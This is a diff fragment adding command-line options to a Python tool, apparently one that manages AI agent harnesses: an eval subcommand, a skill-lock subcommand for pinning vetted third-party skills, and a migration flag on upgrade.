+    p_eval.add_argument("--task", default="", help="Task id or short description (for the report)")
+    p_eval.add_argument("--id", default="")
+    p_eval.add_argument("--fast", action="store_true", help="Score with verify --fast instead of --full")
+    p_eval.add_argument("--verdict-with", dest="verdict_with", default="")
+    p_eval.add_argument("--verdict-without", dest="verdict_without", default="")
+    p_eval.add_argument("--keep-report", dest="keep_report", action="store_true")
+    p_eval.add_argument("--target", default="")
+    p_eval.set_defaults(func=cmd_eval)
+
+    p_lock = sub.add_parser("skill-lock", help="Pin vetted third-party skills and detect later changes")
+    p_lock.add_argument("action", choices=["add", "remove", "verify", "list"])
+    p_lock.add_argument("--name", default="")
+    p_lock.add_argument("--source", default="", help="Where the skill came from, e.g. owner/repo or a URL")
+    p_lock.add_argument("--ref", default="", help="Commit SHA or tag that was vetted")
+    p_lock.add_argument("--target", default="")
+    p_lock.set_defaults(func=cmd_skill_lock)
 
     p_upg = sub.add_parser("upgrade", help="Upgrade runtime scripts without touching SSOT specs/tasks/autonomy")
     p_upg.add_argument("--target", default=".")
     p_upg.add_argument("--dry-run", dest="dry_run", action="store_true")
     p_upg.add_argument("--update-skills", dest="update_skills", action="store_true")
+    p_upg.add_argument("--migrate-to-skills", dest="migrate_to_skills", action="store_true",
+                       help="Convert a legacy 3/4/6 role harness to the solo model (roles become skills; use --dry-run first)")
     p_upg.add_argument("--skip-smoke", dest="skip_smoke", action="store_true")
     p_upg.set_defaults(func=cmd_upgrade)
 
